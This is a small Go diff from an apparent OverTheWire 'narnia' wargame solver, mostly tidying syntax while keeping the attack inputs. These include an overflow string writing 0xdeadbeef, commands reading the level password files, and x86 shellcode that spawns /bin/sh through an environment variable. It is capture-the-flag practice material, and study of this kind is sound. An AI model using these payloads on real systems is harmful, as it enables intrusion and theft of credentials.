@@ -1,4 +1,4 @@
-package main // import "vimagination.zapto.org/overthewire/narnia"
+package main
 
 import (
 	"bytes"
@@ -20,14 +20,14 @@ const (
 
 var (
 	commands = [...][]string{
-		//level 0
-		[]string{
+		// level 0
+		{
 			"/narnia/narnia0;exit\n",
 			"00000000000000000000" + string([]byte{0xef, 0xbe, 0xad, 0xde}) + "\n",
 			"echo -n \"Password:\";cat /etc/narnia_pass/narnia1;exit\n",
 		},
-		//level 1
-		[]string{
+		// level 1
+		{
 			"EGG=\"$(printf \"\\x31\\xc0\\x50\\x68\\x2f\\x2f\\x73\\x68\\x68\\x2f\\x62\\x69\\x6e\\x89\\xe3\\x89\\xc1\\x89\\xc2\\xb0\\x0b\\xcd\\x80\\x31\\xc0\\x40\\xcd\\x80\")\" /narnia/narnia1;exit\n", // Shell Code from http://shell-storm.org/shellcode/files/shellcode-811.php
 			"echo -n \"Password:\";cat /etc/narnia_pass/narnia2;exit\n",
 		},
